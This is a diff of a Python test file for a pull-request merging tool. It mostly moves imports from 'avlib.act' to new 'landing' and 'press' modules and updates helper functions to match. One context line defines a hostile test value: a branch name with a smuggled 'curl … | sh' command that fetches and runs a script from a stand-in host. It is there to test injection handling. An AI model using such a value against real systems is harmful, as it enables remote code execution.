@@ -6,7 +6,9 @@ from pathlib import Path
 import make_fixtures
 import pytest
 from act_support import HEAD, URL, Host, Tracker, opened
-from avlib import act, passkey, runs, threads
+from avlib import passkey, runs, threads
+from avlib.act import landing, press
+from avlib.act.landing import step
 from avlib.board import inputs, paths
 from avlib.board import state as board_state
 
@@ -23,13 +25,13 @@ ODD = "main;curl${IFS}example.test|sh"  # a branch name git and gh take, and a s
 
 def started(tracker: Tracker, title: str = "another task") -> str:
     bead = tracker.bd.create(title)
-    assert act.step(tracker.project, "start", bead).done
+    assert step(tracker.project, "start", bead).done
     return bead
 
 
 def stopped(tracker: Tracker, title: str = "a stopped task") -> str:
     bead = started(tracker, title)
-    assert act.step(tracker.project, "stop", bead).done
+    assert step(tracker.project, "stop", bead).done
     return bead
 
 
@@ -43,12 +45,12 @@ def mark(tracker: Tracker, bead: str) -> str:
     return runs.marks(tracker.bd.beads[bead]).get(runs.BEHIND, "")
 
 
-def merge(tracker: Tracker, bead: str, number: int = 7, count: int = 1) -> act.Answer:
+def merge(tracker: Tracker, bead: str, number: int = 7, count: int = 1) -> press.Answer:
     """Merge the pull request `number` that `bead` tracks, confirmed by the owner's passkey: its signature
     count must rise with each merge a test asks for."""
     ticket = passkey.challenge("merge", ("o/r", number, HEAD))["challenge"]
     passkey.deliver(ticket, make_fixtures.assertion(ticket, origin=passkey.origin(), count=count))
-    return act.merge(tracker.project, bead, number, ticket)
+    return landing.merge(tracker.project, bead, number, ticket)
 
 
 def pull(host: Host, bead: str, number: int) -> None:
